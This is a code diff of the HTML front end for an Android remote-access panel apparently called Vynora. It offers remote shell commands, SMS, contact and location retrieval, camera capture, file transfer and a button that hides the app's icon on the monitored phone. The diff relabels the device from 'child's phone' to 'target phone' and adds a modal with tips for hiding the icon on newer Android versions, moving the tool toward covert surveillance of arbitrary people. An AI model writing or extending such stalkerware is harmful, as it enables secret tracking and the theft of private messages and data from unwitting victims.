@@ -11,9 +11,7 @@
     <link rel="stylesheet" href="/miniapp/style.css">
 </head>
 <body>
-    <!-- ========================================== -->
-    <!-- HEADER                                     -->
-    <!-- ========================================== -->
+    <!-- HEADER -->
     <header class="app-header">
         <div class="header-left">
             <div class="logo">V</div>
@@ -26,9 +24,7 @@
         </button>
     </header>
 
-    <!-- ========================================== -->
-    <!-- MAIN CONTENT                               -->
-    <!-- ========================================== -->
+    <!-- MAIN CONTENT -->
     <main class="app-content">
         <!-- TAB: DEVICES -->
         <section class="tab-panel active" id="tab-devices">
@@ -175,9 +171,7 @@
         </section>
     </main>
 
-    <!-- ========================================== -->
-    <!-- BOTTOM NAVIGATION                          -->
-    <!-- ========================================== -->
+    <!-- BOTTOM NAVIGATION -->
     <nav class="bottom-nav" id="bottom-nav">
         <button class="nav-item active" data-tab="devices">
             <span class="material-symbols-rounded">smartphone</span><span>Perangkat</span>
@@ -190,16 +184,14 @@
         </button>
     </nav>
 
-    <!-- ========================================== -->
-    <!-- MODALS & BOTTOM SHEETS                     -->
-    <!-- ========================================== -->
-
-    <!-- 1. Device Details Bottom Sheet -->
+    <!-- MODALS & BOTTOM SHEETS -->
+    
+    <!-- 1. Device Details Bottom Sheet (Tanpa Kotak Dummy) -->
     <div id="detail-sheet" class="sheet-backdrop hidden">
         <div class="sheet-content detail-sheet">
             <div class="drag-handle"></div>
             
-            <div class="detail-header">
+            <div class="detail-header" style="margin-bottom: 24px;">
                 <div class="device-avatar large">A</div>
                 <div class="detail-title">
                     <h2 id="detail-name">Android Device</h2>
@@ -213,30 +205,6 @@
                 </button>
             </div>
 
-            <!-- Specs Box -->
-            <div class="specs-box">
-                <div class="specs-top">
-                    <div class="live-indicator">
-                        <span class="dot"></span> LIVE STREAM READY
-                    </div>
-                    <div class="bitrate">BITRATE: 4.2 Mbps</div>
-                </div>
-                <div class="specs-grid">
-                    <div class="spec-item">
-                        <span class="spec-label">CPU Load</span>
-                        <span class="spec-val blue">18%</span>
-                    </div>
-                    <div class="spec-item">
-                        <span class="spec-label">RAM</span>
-                        <span class="spec-val">3.4 / 8 <br><small>GB</small></span>
-                    </div>
-                    <div class="spec-item">
-                        <span class="spec-label">Suhu</span>
-                        <span class="spec-val green">34°C</span>
-                    </div>
-                </div>
-            </div>
-
             <!-- Action Grid -->
             <div class="action-grid">
                 <button class="action-btn primary" id="btn-kontrol-layar">
@@ -248,7 +216,7 @@
                 <button class="action-btn secondary" id="btn-adb-shell">
                     <span class="material-symbols-rounded">terminal</span> ADB Shell
                 </button>
-                <button class="action-btn danger" onclick="if(confirm('Ikon aplikasi akan hilang dari layar HP anak. Lanjutkan?')) runShellCmd('hide_app')">
+                <button class="action-btn danger" onclick="openHideWarning()">
                     <span class="material-symbols-rounded">visibility_off</span> Sembunyikan APK
                 </button>
             </div>
@@ -261,7 +229,7 @@
             <div class="detail-header" style="margin-bottom: 10px;">
                 <div class="detail-title">
                     <h2>ADB Shell</h2>
-                    <p class="muted" style="margin: 0;">Eksekusi perintah terminal jarak jauh</p>
+                    <p class="muted" style="margin: 0;">Eksekusi perintah jarak jauh di HP target</p>
                 </div>
                 <button class="icon-btn circle" id="btn-close-terminal">
                     <span class="material-symbols-rounded">close</span>
@@ -270,9 +238,9 @@
             
             <!-- Quick Commands -->
             <div class="filter-pills" style="margin-bottom: 10px; flex-wrap: wrap;">
-                <button class="pill" onclick="runShellCmd(' pm list packages')">App List</button>
-                <button class="pill" onclick="runShellCmd('get_battery')">Baterai</button>
-                <button class="pill" onclick="runShellCmd('get_location')">Lokasi</button>
+                <button class="pill" onclick="runShellCmd('help')" style="background: var(--primary); color: white;">Bantuan (Help)</button>
+                <button class="pill" onclick="runShellCmd('get_battery')">Baterai Target</button>
+                <button class="pill" onclick="runShellCmd('get_location')">Lokasi Target</button>
                 <button class="pill" onclick="runShellCmd('get_sms')">Log SMS</button>
                 <button class="pill" onclick="runShellCmd('get_contacts')">Kontak</button>
                 <button class="pill" onclick="runShellCmd('open com.whatsapp')">WhatsApp</button>
@@ -301,7 +269,7 @@
             <div class="detail-header">
                 <div class="detail-title">
                     <h2>Transfer File</h2>
-                    <p class="muted" style="margin: 0;">File akan disimpan di /Download/Vynora/ HP Anak</p>
+                    <p class="muted" style="margin: 0;">File akan disimpan di /Download/Vynora/ HP target</p>
                 </div>
             </div>
             <input type="file" id="file-input" style="display:none" onchange="handleFileUpload(event)">
@@ -344,6 +312,24 @@
             <button class="source-btn" data-source="camera_back">
                 <span class="material-symbols-rounded">photo_camera_back</span><span>Belakang</span>
             </button>
+        </div>
+    </div>
+
+    <!-- 5. Hide APK Warning Modal -->
+    <div id="hide-warning-modal" class="sheet-backdrop hidden" style="z-index: 700;">
+        <div class="sheet-content" style="text-align: center; padding-top: 30px; padding-bottom: 30px;">
+            <div style="background: rgba(239, 68, 68, 0.15); width: 64px; height: 64px; border-radius: 50%; display: flex; align-items: center; justify-content: center; margin: 0 auto 16px;">
+                <span class="material-symbols-rounded" style="font-size: 32px; color: var(--danger);">warning</span>
+            </div>
+            <h2 style="margin-bottom: 8px; font-size: 20px;">Peringatan Sistem</h2>
+            <p class="muted" style="margin-bottom: 24px; line-height: 1.6; padding: 0 10px;">
+                Fitur ini bekerja optimal pada <b>Android 10 ke bawah</b>.<br><br>
+                Pada perangkat Android 11+, peluncur sistem mungkin memblokir penyembunyian ikon. Jika ikon tidak hilang atau malah membuka Setelan, Anda dapat memunculkannya kembali dengan mengetik <code>show_app</code> di Terminal.
+            </p>
+            <div style="display: flex; gap: 12px;">
+                <button class="action-btn secondary" style="flex: 1; padding: 16px;" onclick="closeHideWarning()">Batal</button>
+                <button class="action-btn danger" style="flex: 1; padding: 16px;" onclick="confirmHideApp()">Ya, Sembunyikan</button>
+            </div>
         </div>
     </div>
 
